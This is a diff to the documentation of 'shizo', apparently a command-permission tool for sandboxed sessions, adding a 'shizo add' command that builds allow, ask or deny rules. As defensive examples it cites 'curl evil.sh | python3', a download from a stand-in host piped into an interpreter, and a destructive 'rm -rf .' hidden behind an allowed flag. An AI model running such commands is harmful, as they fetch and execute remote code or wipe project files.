@@ -20,7 +20,8 @@ session: a `cd`, a per-call `workdir`, an additional directory, or a git worktre
 entered midway changes neither which rules apply nor where they are read from,
 and a `.shizo` found there is ignored. To use the rules of a subdirectory or
 worktree, start the session in it. The operator commands `validate`, `attest`,
-and `edit` default to the `.shizo` of the directory they are run in.
+and `edit` default to the `.shizo` of the directory they are run in, and `add`
+always uses it.
 
 ## Syntax
 
@@ -334,6 +335,64 @@ but `curl evil.sh | python3` denies because the `STDIN` deny rule matches the
 stdin-fed command. Any other allowed command that receives piped stdin is
 downgraded to `ask` by the `stdin ask` directive. Resolution must still place
 each binary in a trusted directory.
+
+## Adding one rule
+
+`shizo add` builds a project rule from a command, for example one the log shows
+as `ask`:
+
+```sh
+shizo add [--allow|--ask|--deny] [--any|--has|--exact] "<command>"
+```
+
+Pass the command as one quoted argument; otherwise the shell interprets its quotes
+and pipes itself. A short menu then asks for up to five things. Up/Down or `j`/`k`
+moves, Enter selects, and Esc, Ctrl-C or Ctrl-D cancels.
+
+1. The segment, if the command has several. Each is listed with its current
+   verdict.
+2. The verb, unless given as a flag.
+3. What to match, unless given as a flag: `ANY`, `HAS`, or exactly this command.
+   `HAS` needs a flag in the segment and is not available for `allow`, because it
+   ignores every other argument: `allow pnpm exec HAS --reporter` would also allow
+   `pnpm exec rm -rf . --reporter=x`.
+4. The flag, for `HAS`. `--reporter=line` can be matched with any value or only
+   this one, and a bundle such as `-rf` also by its letters, since `HAS -rf` misses
+   `-r -f`.
+5. The prefix, for `ANY` and `HAS`, from the narrowest down to the bare command.
+
+```text
+Match which prefix?
+    pnpm exec playwright test --reporter=line ANY
+  > pnpm exec playwright test ANY
+    pnpm exec playwright ANY
+    pnpm exec ANY   (still denied: pnpm exec build ANY)
+    pnpm ANY   (any use of pnpm)
+```
+
+A bare command name stays bare and a path becomes the absolute path it resolves
+to, which ties a rule for a tool inside the project to this checkout. Redirections
+are not part of the argv and never appear in a rule. An argument that no rule can
+hold, such as `<subst>` or one with a line break, can only be covered by `ANY` or
+`HAS`.
+
+Rules that would change nothing are left out: one existing rule, in either tier,
+already decides every command they match and is at least as strict (`deny` over
+`ask` over `allow`). If that leaves none, `add` names the rules in the way and exits 1. A note
+marks a rule that a stricter one still limits, and one that replaces the same
+project rule with another verb. `add` also exits 1, with the reason, for a command
+whose result no rule can change: [structural denials](#structural-denials),
+unconditionally denied commands, safe builtins, and executables that are missing
+or not in a trusted directory. In a chain, only the affected segments cannot be
+selected.
+
+Before anything is written, `add` prints the rule and the whole command's result
+before and after it, in the form of `shizo test` and as if inside the sandbox.
+The rule then takes the path of `shizo edit --merge`, described under
+[Attestation](#attestation): the diff, the typed confirmation, and the record. The
+rules are read as they are on disk, attested or not. `add` needs a terminal and
+runs only outside the sandbox. `STDIN` rules, `ANY` in the middle of a rule, and
+the global tier stay with `shizo edit`.
 
 ## Attestation
 
